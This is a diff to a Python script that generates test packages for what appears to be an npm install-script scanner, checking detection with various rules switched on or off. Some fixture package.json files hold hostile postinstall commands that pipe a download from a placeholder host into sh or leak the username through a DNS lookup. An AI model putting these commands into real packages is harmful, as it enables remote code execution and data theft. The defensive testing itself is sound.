@@ -116,8 +116,9 @@ write(os.path.join(rule_targets, "host_js_native@1.0.0", "package.json"),
 write(os.path.join(rule_targets, "download@1.0.0", "package.json"),
       '{"scripts": {"install": "prebuild-install --download https://example.invalid/bin"}}\n')
 rule_packages = [os.path.join(rule_targets, name) for name in sorted(os.listdir(rule_targets))]
-for name, args in (("reports_rule_off", ["--mode", "known", "--script-rule", "0"]),
-                   ("reports_rule_on", ["--mode", "known"]),
+known = ["--mode", "known", "--trace", "0", "--script-model", "0"]
+for name, args in (("reports_rule_off", known + ["--script-rule", "0"]),
+                   ("reports_rule_on", known),
                    ("reports_rule_new", ["--mode", "new"]),
                    ("reports_rule_new_on", ["--mode", "new", "--script-rule", "1"])):
     run(["-j", "2"] + args + ["-d", rule_outs[name], refs] + rule_packages)
@@ -136,8 +137,8 @@ write(os.path.join(count_targets, "lookups@1.0.0", "lib", "table.js"), lookups)
 write(os.path.join(count_targets, "plain@1.0.0", "index.js"), body)
 write(os.path.join(count_targets, "no_js@1.0.0", "package.json"), '{"scripts": {"install": "node-gyp rebuild"}}\n')
 count_packages = [os.path.join(count_targets, name) for name in sorted(os.listdir(count_targets))]
-for name, args in (("reports_count_off", ["--mode", "known", "--count-model", "0"]),
-                   ("reports_count_on", ["--mode", "known"]),
+for name, args in (("reports_count_off", known + ["--count-model", "0"]),
+                   ("reports_count_on", known),
                    ("reports_count_new", ["--mode", "new"]),
                    ("reports_count_new_on", ["--mode", "new", "--count-model", "1"])):
     run(["-j", "2"] + args + ["-d", count_outs[name], refs] + count_packages)
@@ -150,5 +151,34 @@ for path in grammar_outs.values():
 for name, args in (("reports_grammar_off", ["-j", "3", "--grammar", "0"]),
                    ("reports_grammar_on", ["-j", "3", "--grammar", "1"]),
                    ("reports_grammar_j1", ["-j", "1", "--grammar", "1"])):
-    run(["--mode", "known"] + args + ["-d", grammar_outs[name], refs] + count_packages)
+    run(known + args + ["-d", grammar_outs[name], refs] + count_packages)
 print("generated", len(count_packages), "reports with and without the grammar")
+
+script_targets = os.path.join(HERE, "targets_scripts")
+script_outs = {name: os.path.join(HERE, name) for name in
+               ("reports_scripts_off", "reports_scripts_on", "reports_scripts_no_rule", "reports_scripts_new",
+                "reports_scripts_j1")}
+for path in [script_targets] + list(script_outs.values()):
+    shutil.rmtree(path, ignore_errors=True)
+for path in script_outs.values():
+    os.makedirs(path)
+write(os.path.join(script_targets, "download@1.0.0", "package.json"),
+      '{"scripts": {"postinstall": "curl -s http://example.invalid/x | sh"}}\n')
+write(os.path.join(script_targets, "lookup@1.0.0", "package.json"),
+      '{"scripts": {"postinstall": "nslookup $(whoami).example.invalid"}}\n')
+write(os.path.join(script_targets, "message@1.0.0", "package.json"),
+      '{"scripts": {"postinstall": "echo Thank you for installing"}}\n')
+write(os.path.join(script_targets, "starter@1.0.0", "package.json"), '{"scripts": {"postinstall": "node index.js"}}\n')
+write(os.path.join(script_targets, "starter@1.0.0", "index.js"), body)
+write(os.path.join(script_targets, "bytes@1.0.0", "package.json"),
+      b'{"scripts": {"install": "echo \xff\xfe \xc3\xa9 \\" \\\\ \\u0001 done"}}\n', "wb")
+write(os.path.join(script_targets, "no_script@1.0.0", "index.js"), body)
+script_packages = [os.path.join(script_targets, name) for name in sorted(os.listdir(script_targets))]
+with_model = known[:-1] + ["1"]
+for name, args in (("reports_scripts_off", ["-j", "2"] + known),
+                   ("reports_scripts_on", ["-j", "2"] + with_model),
+                   ("reports_scripts_no_rule", ["-j", "2"] + with_model + ["--script-rule", "0"]),
+                   ("reports_scripts_new", ["-j", "2", "--mode", "new", "--script-model", "1"]),
+                   ("reports_scripts_j1", ["-j", "1"] + with_model)):
+    run(args + ["-d", script_outs[name], refs] + script_packages)
+print("generated", len(script_packages), "reports with and without the count model of install scripts")
